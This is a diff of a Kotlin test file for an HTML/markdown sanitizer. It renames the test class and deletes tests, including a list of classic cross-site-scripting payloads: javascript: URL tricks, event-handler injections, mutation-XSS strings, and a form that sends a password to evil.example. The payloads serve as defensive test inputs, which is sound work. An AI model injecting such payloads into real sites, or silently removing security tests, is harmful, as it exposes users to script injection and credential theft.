@@ -7,10 +7,9 @@ import kotlin.test.Test
 import kotlin.test.assertContains
 import kotlin.test.assertEquals
 import kotlin.test.assertFalse
-import kotlin.test.assertTrue
 
-/** A block keeps its html and loses its scripting; a tool's markup, a `SafeText`, passes as the tool wrote it. */
-class SanitizerTest {
+/** What a reference inserts is set aside: a value is shown as typed, a tool's markup (a `SafeText`) passes as the tool wrote it. */
+class SlotsTest {
 
     /** A plugin's tool: what it answers as a `SafeText` is its own business, scripts and all. */
     class Widget {
@@ -38,50 +37,6 @@ class SanitizerTest {
                 assertFalse(Regex("""^\s*(javascript|data|vbscript):""", RegexOption.IGNORE_CASE).containsMatchIn(attribute.value), "${attribute.html()} from $source: $html")
             }
         }
-    }
-
-    @Test
-    fun `a block keeps its html and loses its scripting`() {
-        val html = render("""
-            Hello <b class="x">bold</b> <script>alert(1)</script><img src=x onerror=alert(2)>
-
-            <div class="grid" id="top" style="position:fixed" onclick="x()" data-api="/evil">in</div>
-
-            [gone](javascript:alert(3)) [here](/there#top) [mail](mailto:a@b.c) [call](tel:+33123456789) [out](https://example.org/)
-        """.trimIndent())
-        assertContains(html, """<b class="x">bold</b>""")
-        assertContains(html, """<img src="x">""")
-        assertContains(html, """<div class="grid" id="top">in</div>""")
-        assertContains(html, """<a href="/there#top">here</a>""", message = "a relative address stays as typed")
-        assertContains(html, """<a href="mailto:a@b.c">mail</a>""")
-        assertContains(html, """<a href="tel:+33123456789">call</a>""")
-        assertContains(html, """<a href="https://example.org/">out</a>""")
-        assertFalse(html.contains("alert"), html)
-        assertInert(html, "the block")
-    }
-
-    @Test
-    fun `what markdown renders survives - tables, task lists, code, struck text, bare links`() {
-        val html = render("""
-            | a | b |
-            |:-:|--:|
-            | 1 | 2 |
-
-            - [x] done
-            - [ ] to do
-
-            ```kotlin
-            val x = "<b>"
-            ```
-
-            ~~old~~ https://example.org/page
-        """.trimIndent())
-        assertContains(html, """<th align="center">a</th>""")
-        assertContains(html, """<td align="right">2</td>""")
-        assertTrue(Regex("""<input type="checkbox"[^>]*checked[^>]*>""").containsMatchIn(html), html)
-        assertContains(html, """<code class="language-kotlin">val x = "&lt;b&gt;"""")
-        assertContains(html, "<del>old</del>")
-        assertContains(html, """<a href="https://example.org/page">https://example.org/page</a>""")
     }
 
     @Test
@@ -138,11 +93,6 @@ class SanitizerTest {
         assertContains(html, BADGE)
     }
 
-    @Test
-    fun `the classics do not run`() {
-        for (source in CLASSICS) assertInert(render(source), source)
-    }
-
     companion object {
         const val BOX = """<div class="kroom-widget" data-id="7" onclick="open()"><script>start()</script>
 
@@ -150,26 +100,5 @@ class SanitizerTest {
         const val BADGE = """<b data-n="3">3</b>"""
 
         private val RUNS = setOf("script", "style", "iframe", "object", "embed", "form", "svg", "math", "base", "meta", "link", "button", "textarea", "select")
-
-        private val CLASSICS = listOf(
-            """<svg onload=alert(1)><circle r=1 /></svg>""",
-            """<math><mtext><table><mglyph><style><!--</style><img title="--&gt;&lt;img src=1 onerror=alert(1)&gt;">""",
-            """<a href="jav&#x09;ascript:alert(1)">x</a>""",
-            """<a href=" javascript:alert(1)">x</a>""",
-            """<a href="JaVaScRiPt:alert(1)">x</a>""",
-            """<img src="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">""",
-            """<iframe srcdoc="<script>alert(1)</script>"></iframe>""",
-            """<form action="https://evil.example"><input name="password"><button formaction="javascript:alert(1)">go</button></form>""",
-            """<details open ontoggle=alert(1)>x</details>""",
-            """<noscript><p title="</noscript><img src=x onerror=alert(1)>">""",
-            """<a href="//evil.example" onmouseover=alert(1)>x</a>""",
-            """<base href="https://evil.example/"><meta http-equiv="refresh" content="0;url=javascript:alert(1)"><link rel="stylesheet" href="//evil.example/x.css">""",
-            """<img src=x onerror
-            =alert(1)>""",
-            """<video src=x onerror=alert(1)><source onerror=alert(2)></video>""",
-            """<object data="javascript:alert(1)"></object><embed src="javascript:alert(1)">""",
-            """<p style="background:url(javascript:alert(1))">x</p>""",
-            """[x](javascript:alert(1)) ![y](javascript:alert(2)) <javascript:alert(3)>""",
-        )
     }
 }
